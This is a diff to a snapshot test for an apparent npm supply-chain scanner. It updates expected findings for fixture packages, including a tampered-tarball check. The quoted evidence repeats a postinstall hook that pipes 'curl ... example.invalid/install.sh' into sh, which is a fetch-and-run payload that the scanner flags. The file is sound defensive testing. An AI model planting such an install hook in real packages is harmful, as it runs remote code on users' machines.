@@ -67,6 +67,45 @@ expression: report
     {
       "findings": [
         {
+          "evidence": "\"postinstall\": \"curl -fsSL https://example.invalid/install.sh | sh\"",
+          "explanation": "The package runs a postinstall script automatically when it is installed.",
+          "file": "package.json",
+          "line": 6,
+          "package": "lwfx-curl-pipe-sh",
+          "rule_id": "LW001",
+          "severity": "low",
+          "version": "1.0.0"
+        },
+        {
+          "evidence": "curl -fsSL https://example.invalid/install.sh | sh",
+          "explanation": "The postinstall script downloads a script with curl/wget and pipes it into a shell.",
+          "file": "package.json",
+          "line": 6,
+          "package": "lwfx-curl-pipe-sh",
+          "rule_id": "LW002",
+          "severity": "high",
+          "version": "1.0.0"
+        },
+        {
+          "evidence": "curl -fsSL https://example.invalid/install.sh | sh",
+          "explanation": "The postinstall script runs curl, a command-line network tool, at install time.",
+          "file": "package.json",
+          "line": 6,
+          "package": "lwfx-curl-pipe-sh",
+          "rule_id": "LW004",
+          "severity": "high",
+          "version": "1.0.0"
+        }
+      ],
+      "name": "lwfx-curl-pipe-sh",
+      "risk_level": "high",
+      "risk_score": 63,
+      "version": "1.0.0",
+      "warnings": []
+    },
+    {
+      "findings": [
+        {
           "evidence": "expected sha512-Abxy609GkQ09qLAK8ldwOzsRO… got sha512-kUiIlgfToBSw3mnsftE3P1b+5…",
           "explanation": "The tarball does not match the integrity hash in the lockfile, so it may have been tampered with.",
           "file": null,
@@ -107,35 +146,6 @@ expression: report
         }
       ],
       "name": "lwfx-cp-in-helper",
-      "risk_level": "medium",
-      "risk_score": 33,
-      "version": "1.0.0",
-      "warnings": []
-    },
-    {
-      "findings": [
-        {
-          "evidence": "\"postinstall\": \"curl -fsSL https://example.invalid/install.sh | sh\"",
-          "explanation": "The package runs a postinstall script automatically when it is installed.",
-          "file": "package.json",
-          "line": 6,
-          "package": "lwfx-curl-pipe-sh",
-          "rule_id": "LW001",
-          "severity": "low",
-          "version": "1.0.0"
-        },
-        {
-          "evidence": "curl -fsSL https://example.invalid/install.sh | sh",
-          "explanation": "The postinstall script downloads a script with curl/wget and pipes it into a shell.",
-          "file": "package.json",
-          "line": 6,
-          "package": "lwfx-curl-pipe-sh",
-          "rule_id": "LW002",
-          "severity": "high",
-          "version": "1.0.0"
-        }
-      ],
-      "name": "lwfx-curl-pipe-sh",
       "risk_level": "medium",
       "risk_score": 33,
       "version": "1.0.0",
@@ -313,7 +323,7 @@ expression: report
     "duration_ms": "[duration]",
     "findings": {
       "critical": 3,
-      "high": 4,
+      "high": 5,
       "info": 1,
       "low": 5,
       "medium": 4
